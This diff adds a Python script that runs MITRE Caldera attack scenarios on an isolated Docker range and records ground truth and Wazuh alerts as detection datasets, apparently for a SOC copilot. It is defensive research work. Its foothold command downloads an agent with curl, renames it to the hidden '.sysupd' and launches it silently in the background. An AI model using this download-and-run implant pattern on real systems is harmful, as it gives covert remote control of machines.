@@ -1,0 +1,322 @@
+"""Run one attack scenario on the range and save it as a self-contained dataset.
+
+    ~/venv/bin/python lab/run_scenario.py --scenario s2-data-theft-ftp --seed 7
+    ~/venv/bin/python lab/run_scenario.py --scenario all --repeat 3      # batch
+
+What one run does (R2.3-R2.5, R1.3):
+  1. re-creates the four range hosts from their images (clean state) with the
+     run's benign-noise level, and waits until their Wazuh agents are active;
+  2. lets benign activity run for a warm-up period;
+  3. places the first Caldera agent on web-01 (assumed breach: initial access is
+     out of scope) and starts the scenario's adversary profile (stock abilities);
+  4. waits for the operation to finish plus a settle time for late alerts;
+  5. saves runs/<run_id>/: meta.json, ground_truth.jsonl (every executed step:
+     time, host, ATT&CK id, outcome), alerts.raw.jsonl (Wazuh alerts of the run
+     window), alerts.jsonl (normalized), benign.jsonl (benign ground truth).
+Variation between runs (R2.4) comes from the seed: noise level, agent beacon
+interval, jitter and warm-up time.
+
+Only Caldera's REST API and `docker` are used. Everything stays inside the range.
+"""
+
+from __future__ import annotations
+
+import argparse
+import base64
+import json
+import random
+import re
+import subprocess
+import sys
+import time
+import urllib.request
+from datetime import datetime, timedelta, timezone
+from pathlib import Path
+
+LAB = Path(__file__).resolve().parent
+REPO = LAB.parent
+sys.path.insert(0, str(REPO / "src"))
+
+from soc_copilot.models import BenignAction, GroundTruthStep, RunMeta  # noqa: E402
+
+CALDERA = "http://127.0.0.1:8888/api/v2"
+SOURCE_ID = "5f1c2e7a-4b1d-4c8e-9f00-50c0c0110001"  # lab/caldera/sources/range-facts.yml
+ATOMIC_PLANNER = "aaa7c857-37a0-4c4a-85f7-4e9f7f30e31a"
+SCENARIOS = {
+    "s1-recon-lateral": "0c5a1e01-50c0-4c01-9000-000000000001",
+    "s2-data-theft-ftp": "0c5a1e01-50c0-4c01-9000-000000000002",
+    "s3-c2-exfil-persist": "0c5a1e01-50c0-4c01-9000-000000000003",
+}
+HOSTS = {"web-01": "10.10.0.11", "db-01": "10.10.0.12", "ws-01": "10.10.0.13", "sink-01": "10.10.0.99"}
+IP_TO_HOST = {ip: h for h, ip in HOSTS.items()}
+CONTAINER = "soc-lab-{}-1"
+FOOTHOLD_CMD = (
+    'cd /tmp && curl -s -X POST -H "file:sandcat.go" -H "platform:linux" '
+    "http://caldera:8888/file/download -o .sysupd && chmod +x .sysupd && "
+    "(setsid nohup ./.sysupd -server http://caldera:8888 -group red >/dev/null 2>&1 &)"
+)
+STATUS = {0: "success", 1: "failed", 124: "timeout"}
+
+
+def log(msg: str) -> None:
+    print(f"[{datetime.now(timezone.utc):%H:%M:%S}] {msg}", flush=True)
+
+
+def env() -> dict[str, str]:
+    out = {}
+    for line in (LAB / "secrets" / "lab.env").read_text().splitlines():
+        if "=" in line and not line.startswith("#"):
+            k, v = line.split("=", 1)
+            out[k] = v
+    return out
+
+
+SECRETS = env()
+
+
+def api(method: str, path: str, body: dict | None = None):
+    req = urllib.request.Request(
+        CALDERA + path,
+        method=method,
+        data=json.dumps(body).encode() if body is not None else None,
+        headers={"KEY": SECRETS["CALDERA_API_KEY_RED"], "Content-Type": "application/json"},
+    )
+    with urllib.request.urlopen(req, timeout=30) as r:
+        raw = r.read()
+    return json.loads(raw) if raw else None
+
+
+def sh(*args: str, check: bool = True, capture: bool = True) -> str:
+    res = subprocess.run(list(args), capture_output=capture, text=True)
+    if check and res.returncode != 0:
+        raise RuntimeError(f"{' '.join(args)} failed: {res.stderr.strip()}")
+    return res.stdout if capture else ""
+
+
+def compose(*args: str, noise: int | None = None) -> str:
+    cmd = ["docker", "compose", "--env-file", str(LAB / "secrets" / "lab.env"), "-f", str(LAB / "docker-compose.yml")]
+    full_env = None
+    if noise is not None:
+        import os
+
+        full_env = dict(os.environ, BENIGN_NOISE=str(noise))
+    res = subprocess.run(cmd + list(args), capture_output=True, text=True, env=full_env)
+    if res.returncode != 0:
+        raise RuntimeError(f"compose {' '.join(args)} failed: {res.stderr.strip()}")
+    return res.stdout
+
+
+def parse_ts(value: str) -> datetime:
+    """Caldera '2026-11-22T13:35:10Z' / Wazuh '2026-11-22T13:35:10.123+0000' -> aware UTC."""
+    value = value.replace("Z", "+00:00")
+    value = re.sub(r"([+-]\d\d)(\d\d)$", r"\1:\2", value)
+    return datetime.fromisoformat(value).astimezone(timezone.utc)
+
+
+# ----------------------------------------------------------------------- steps
+
+
+def reset_range(noise: int) -> None:
+    log(f"re-creating range hosts (noise={noise})")
+    compose("up", "-d", "--force-recreate", "web-01", "db-01", "ws-01", "sink-01", noise=noise)
+    for _ in range(60):
+        out = compose("exec", "-T", "wazuh-manager", "/var/ossec/bin/agent_control", "-l")
+        active = sum(1 for h in HOSTS if re.search(rf"Name: {h}, .*Active", out))
+        if active == len(HOSTS):
+            log("all 4 agents active")
+            return
+        time.sleep(5)
+    raise RuntimeError("Wazuh agents did not become active")
+
+
+def clear_caldera_agents() -> None:
+    for agent in api("GET", "/agents") or []:
+        api("DELETE", f"/agents/{agent['paw']}")
+
+
+def place_foothold() -> datetime:
+    t = datetime.now(timezone.utc)
+    sh("docker", "exec", CONTAINER.format("web-01"), "bash", "-c", FOOTHOLD_CMD)
+    for _ in range(40):
+        if any(a["host"] == "web-01" for a in api("GET", "/agents") or []):
+            log("foothold agent on web-01 registered")
+            return t
+        time.sleep(2)
+    raise RuntimeError("foothold agent did not register")
+
+
+def run_operation(name: str, adversary_id: str, jitter: str, timeout_s: int) -> dict:
+    op = api("POST", "/operations", {
+        "name": name, "adversary": {"adversary_id": adversary_id}, "source": {"id": SOURCE_ID},
+        "planner": {"id": ATOMIC_PLANNER}, "group": "red", "auto_close": True,
+        "jitter": jitter, "state": "running",
+    })
+    log(f"operation {op['id']} started")
+    deadline = time.time() + timeout_s
+    while time.time() < deadline:
+        op = api("GET", f"/operations/{op['id']}")
+        if op["state"] == "finished":
+            log("operation finished")
+            return op
+        time.sleep(5)
+    api("PATCH", f"/operations/{op['id']}", {"state": "finished"})
+    log("operation timed out; stopped")
+    return api("GET", f"/operations/{op['id']}")
+
+
+def ground_truth(op: dict, foothold_ts: datetime) -> list[GroundTruthStep]:
+    links = api("GET", f"/operations/{op['id']}/links") or []
+    steps = [GroundTruthStep(
+        step_id=f"foothold-{op['id'][:8]}", order=0, ts_start=foothold_ts,
+        ts_end=foothold_ts + timedelta(seconds=5), host="web-01",
+        ability_name="Initial agent placed on web-01 (assumed breach)", tactic="command-and-control",
+        technique_id="T1105", technique_name="Ingress Tool Transfer", command=FOOTHOLD_CMD,
+        outcome="success",
+    )]
+    links = [lk for lk in links if lk.get("collect") or lk.get("finish")]
+    links.sort(key=lambda lk: lk.get("collect") or lk.get("decide"))
+    for i, lk in enumerate(links, start=1):
+        cmd = lk.get("plaintext_command") or ""
+        if not cmd:
+            try:
+                cmd = base64.b64decode(lk.get("command", "")).decode("utf-8", "replace")
+            except Exception:
+                cmd = lk.get("command", "")
+        targets = sorted({IP_TO_HOST[ip] for ip in re.findall(r"10\.10\.0\.\d+", cmd) if ip in IP_TO_HOST} - {lk["host"]})
+        ab = lk["ability"]
+        status = int(lk.get("status", -1))
+        steps.append(GroundTruthStep(
+            step_id=lk["id"], order=i,
+            ts_start=parse_ts(lk.get("collect") or lk["decide"]),
+            ts_end=parse_ts(lk["finish"]) if lk.get("finish") else None,
+            host=lk["host"], target_hosts=targets, paw=lk["paw"], ability_id=ab["ability_id"],
+            ability_name=ab["name"], tactic=ab["tactic"], technique_id=ab["technique_id"],
+            technique_name=ab["technique_name"], command=cmd.strip(),
+            outcome=STATUS.get(status, "skipped" if status < 0 else "unknown"),
+            pid=int(lk["pid"]) if str(lk.get("pid", "")).isdigit() else None,
+        ))
+    return steps
+
+
+def collect_alerts(t0: datetime, t1: datetime) -> list[dict]:
+    raw = compose("exec", "-T", "wazuh-manager", "cat", "/var/ossec/logs/alerts/alerts.json")
+    out = []
+    for line in raw.splitlines():
+        try:
+            a = json.loads(line)
+            ts = parse_ts(a["timestamp"])
+        except (ValueError, KeyError):
+            continue
+        if t0 <= ts <= t1 and a.get("agent", {}).get("name") in HOSTS:
+            out.append(a)
+    return out
+
+
+def collect_benign(t0: datetime, t1: datetime) -> list[BenignAction]:
+    out = []
+    for h in HOSTS:
+        raw = sh("docker", "exec", CONTAINER.format(h), "cat", "/var/log/benign/actions.jsonl", check=False)
+        for line in raw.splitlines():
+            try:
+                b = BenignAction.model_validate_json(line)
+            except ValueError:
+                continue
+            if t0 <= b.ts <= t1:
+                out.append(b)
+    return sorted(out, key=lambda b: b.ts)
+
+
+def stop_agents() -> None:
+    for h in ("web-01", "db-01"):
+        sh("docker", "exec", CONTAINER.format(h), "bash", "-c", "pkill -f sandcat; pkill -f .sysupd; true", check=False)
+
+
+def write_run(root: Path, meta: RunMeta, raw_alerts: list[dict], steps, benign) -> Path:
+    d = root / meta.run_id
+    d.mkdir(parents=True, exist_ok=False)
+    (d / "meta.json").write_text(meta.model_dump_json(indent=2), encoding="utf-8")
+    with open(d / "alerts.raw.jsonl", "w", encoding="utf-8") as f:
+        for a in raw_alerts:
+            f.write(json.dumps(a) + "\n")
+    with open(d / "ground_truth.jsonl", "w", encoding="utf-8") as f:
+        for s in steps:
+            f.write(s.model_dump_json() + "\n")
+    with open(d / "benign.jsonl", "w", encoding="utf-8") as f:
+        for b in benign:
+            f.write(b.model_dump_json() + "\n")
+    try:  # normalized alerts, if the Copilot's ingest module is available
+        from soc_copilot.ingest.wazuh import normalize_wazuh_alert
+
+        with open(d / "alerts.jsonl", "w", encoding="utf-8") as f:
+            for a in raw_alerts:
+                f.write(normalize_wazuh_alert(a).model_dump_json() + "\n")
+    except Exception as exc:  # noqa: BLE001 - raw alerts are the source of truth
+        log(f"normalized alerts skipped: {exc}")
+    return d
+
+
+def git_sha() -> str:
+    try:
+        return sh("git", "-C", str(REPO), "rev-parse", "--short", "HEAD").strip()
+    except Exception:  # noqa: BLE001
+        return "unknown"
+
+
+def run_one(scenario: str, seed: int, root: Path, timeout_s: int) -> Path:
+    rng = random.Random(seed)
+    noise = rng.choice([1, 2, 3])
+    sleep_min, sleep_max = rng.choice([(2, 5), (3, 8), (5, 12)])
+    jitter = rng.choice(["2/4", "3/6", "4/8"])
+    warmup = rng.randint(45, 120)
+    settle = 45
+    run_id = f"{datetime.now(timezone.utc):%Y%m%dT%H%M%S}_{scenario}_s{seed}"
+    log(f"=== {run_id}: noise={noise} sleep={sleep_min}-{sleep_max} jitter={jitter} warmup={warmup}s")
+
+    reset_range(noise)
+    clear_caldera_agents()
+    api("PATCH", "/config/agents", {"sleep_min": sleep_min, "sleep_max": sleep_max, "untrusted_timer": 90, "watchdog": 0})
+    t0 = datetime.now(timezone.utc)
+    log(f"benign warm-up {warmup}s")
+    time.sleep(warmup)
+    foothold_ts = place_foothold()
+    op = run_operation(run_id, SCENARIOS[scenario], jitter, timeout_s)
+    steps = ground_truth(op, foothold_ts)
+    log(f"settling {settle}s for late alerts")
+    time.sleep(settle)
+    stop_agents()
+    t1 = datetime.now(timezone.utc)
+
+    raw_alerts = collect_alerts(t0, t1)
+    benign = collect_benign(t0, t1)
+    meta = RunMeta(
+        run_id=run_id, scenario=scenario, adversary_id=SCENARIOS[scenario], started_at=t0, ended_at=t1,
+        settings={"seed": seed, "noise": noise, "agent_sleep": [sleep_min, sleep_max], "jitter": jitter,
+                  "warmup_s": warmup, "settle_s": settle, "operation_id": op["id"]},
+        tool_versions={"caldera": "5.3.0", "wazuh": "4.14.10", "soc_copilot": git_sha()},
+        hosts=HOSTS,
+    )
+    d = write_run(root, meta, raw_alerts, steps, benign)
+    ok = sum(s.outcome == "success" for s in steps)
+    log(f"saved {d.name}: {len(steps)} steps ({ok} ok), {len(raw_alerts)} alerts, {len(benign)} benign actions")
+    return d
+
+
+def main() -> int:
+    p = argparse.ArgumentParser(description=__doc__, formatter_class=argparse.RawDescriptionHelpFormatter)
+    p.add_argument("--scenario", required=True, choices=[*SCENARIOS, "all"])
+    p.add_argument("--seed", type=int, default=None)
+    p.add_argument("--repeat", type=int, default=1)
+    p.add_argument("--out", type=Path, default=REPO / "runs")
+    p.add_argument("--timeout", type=int, default=900)
+    args = p.parse_args()
+    scenarios = list(SCENARIOS) if args.scenario == "all" else [args.scenario]
+    base = args.seed if args.seed is not None else int(time.time()) % 10000
+    args.out.mkdir(parents=True, exist_ok=True)
+    for r in range(args.repeat):
+        for i, sc in enumerate(scenarios):
+            run_one(sc, base + r * 100 + i, args.out, args.timeout)
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
